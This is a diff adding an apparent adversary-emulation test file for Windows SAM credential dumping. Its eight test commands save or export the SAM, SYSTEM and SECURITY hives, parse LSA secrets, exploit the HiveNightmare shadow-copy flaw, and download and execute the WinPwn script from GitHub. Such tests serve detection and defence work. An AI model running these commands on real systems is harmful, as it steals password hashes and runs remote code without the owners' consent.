@@ -1,0 +1,55 @@
+{
+  "ID": "T1003.002",
+  "Title": "OS Credential Dumping: Security Account Manager",
+  "Description": "This technique covers methods adversaries use to extract credential material (password hashes, cached credentials, and LSA secrets) from the Windows SAM, SYSTEM, and SECURITY registry hives or their volume shadow copy backups, typically for offline cracking or pass-the-hash attacks.",
+  "atomic_tests": [
+    {
+      "title": "Registry dump of SAM, creds, and secrets",
+      "auto_generated_guid": "5c2571d0-1572-416d-9676-812e64ca9f44",
+      "description": "Saves the SAM, SYSTEM, and SECURITY registry hives to files in %temp% using reg save.",
+      "command": "reg save HKLM\\sam %temp%\\sam\nreg save HKLM\\system %temp%\\system\nreg save HKLM\\security %temp%\\security\n"
+    },
+    {
+      "title": "Registry parse with pypykatz",
+      "auto_generated_guid": "a96872b2-cbf3-46cf-8eb4-27e8c0e85263",
+      "description": "Uses pypykatz to parse live LSA secrets and extract stored credentials.",
+      "command": "\"#{venv_path}\\Scripts\\pypykatz\" live lsa \n"
+    },
+    {
+      "title": "esentutl.exe SAM copy",
+      "auto_generated_guid": "a90c2f4d-6726-444e-99d2-a00cd7c20480",
+      "description": "Uses esentutl.exe to copy the SAM hive (or other files/hives) via volume shadow snapshot to a destination path.",
+      "command": "esentutl.exe /y /vss #{file_path} /d #{copy_dest}/#{file_name}\n"
+    },
+    {
+      "title": "PowerDump Hashes and Usernames from Registry",
+      "auto_generated_guid": "804f28fc-68fc-40da-b5a2-e9d0bce5c193",
+      "description": "Imports and runs the PowerDump PowerShell module to dump hashes and usernames from the registry.",
+      "command": "Write-Host \"STARTING TO SET BYPASS and DISABLE DEFENDER REALTIME MON\" -fore green\nImport-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\PowerDump.ps1\"\nInvoke-PowerDump"
+    },
+    {
+      "title": "dump volume shadow copy hives with certutil",
+      "auto_generated_guid": "eeb9751a-d598-42d3-b11c-c122d9c3f6c7",
+      "description": "Uses certutil to copy a target registry hive from volume shadow copies, exploiting the HiveNightmare/SeriousSAM vulnerability.",
+      "command": "for /L %a in (1,1,#{limit}) do @(certutil -f -v -encodehex \"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy%a\\Windows\\System32\\config\\#{target_hive}\" %temp%\\#{target_hive}vss%a 2 >nul 2>&1) & dir /B %temp%\\#{target_hive}vss*\n"
+    },
+    {
+      "title": "dump volume shadow copy hives with System.IO.File",
+      "auto_generated_guid": "9d77fed7-05f8-476e-a81b-8ff0472c64d0",
+      "description": "Uses the .NET System.IO.File class in PowerShell to copy a target registry hive from volume shadow copies, exploiting the HiveNightmare/SeriousSAM vulnerability.",
+      "command": "1..#{limit} | % { \n try { [System.IO.File]::Copy(\"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy$_\\Windows\\System32\\config\\#{target_hive}\" , \"$env:TEMP\\#{target_hive}vss$_\", \"true\") } catch {}\n ls \"$env:TEMP\\#{target_hive}vss$_\" -ErrorAction Ignore\n}\n"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - Dump SAM-File for NTLM Hashes",
+      "auto_generated_guid": "0c0f5f06-166a-4f4d-bb4a-719df9a01dbb",
+      "description": "Downloads and executes the WinPwn script, then invokes its samfile function to dump the SAM file for NTLM hashes.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nsamfile -consoleoutput -noninteractive  "
+    },
+    {
+      "title": "Dumping of SAM, creds, and secrets(Reg Export)",
+      "auto_generated_guid": "21df41be-cdd8-4695-a650-c3981113aa3c",
+      "description": "Exports the SAM, SYSTEM, and SECURITY registry hives to files in %temp% using reg export.",
+      "command": "reg export HKLM\\sam %temp%\\sam\nreg export HKLM\\system %temp%\\system\nreg export HKLM\\security %temp%\\security\n"
+    }
+  ]
+}
